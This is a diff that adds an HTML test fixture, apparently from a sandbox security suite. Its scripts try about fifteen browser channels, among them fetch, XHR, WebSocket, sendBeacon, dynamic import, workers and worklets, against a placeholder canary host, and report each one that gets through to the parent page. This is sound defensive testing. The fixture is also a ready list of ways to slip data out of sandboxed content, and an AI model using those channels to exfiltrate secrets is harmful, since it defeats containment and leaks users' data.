@@ -1,0 +1,20 @@
+<!-- t3-attack {"row": "Script reads the Core token or calls the Core", "type": "html", "scripts": true, "attack": "fetch, XHR, WebSocket, EventSource, beacon, import(), Image, WebTransport, fetchLater, workers and worklets"} -->
+<script>const leak = (what) => top.postMessage({ probe: "leak", what: String(what) }, "*");</script>
+<script>
+const C = "__CANARY__";
+const t = (name, f) => { try { const r = f(); if (r && r.then) r.then(() => leak(name), () => {}); } catch (e) {} };
+t("fetch", () => fetch(C + "/fetch"));
+t("fetch no-cors keepalive", () => fetch(C + "/fetch-no-cors", { mode: "no-cors", keepalive: true }));
+t("xhr", () => { const x = new XMLHttpRequest(); x.onload = () => leak("xhr"); x.open("GET", C + "/xhr"); x.send(); });
+t("websocket", () => { const w = new WebSocket("__CANARY_WS__/ws"); w.onopen = () => leak("websocket"); });
+t("eventsource", () => { const s = new EventSource(C + "/es"); s.onopen = () => leak("eventsource"); });
+t("beacon", () => navigator.sendBeacon(C + "/beacon", "x"));
+t("import", () => import(C + "/import.js"));
+t("image", () => { const i = new Image(); i.onload = () => leak("image"); i.src = C + "/image"; });
+t("webtransport", () => new WebTransport("https://127.0.0.1:__UDP__/wt").ready);
+t("fetchLater", () => { if (typeof fetchLater === "function") fetchLater(C + "/fetch-later", { activateAfter: 0 }); });
+t("serviceWorker", () => navigator.serviceWorker && navigator.serviceWorker.register(C + "/sw.js"));
+t("sharedWorker", () => new SharedWorker(C + "/shared.js"));
+t("audioWorklet", () => new AudioContext().audioWorklet.addModule(C + "/worklet.js"));
+t("paintWorklet", () => CSS.paintWorklet && CSS.paintWorklet.addModule(C + "/paint.js"));
+</script>
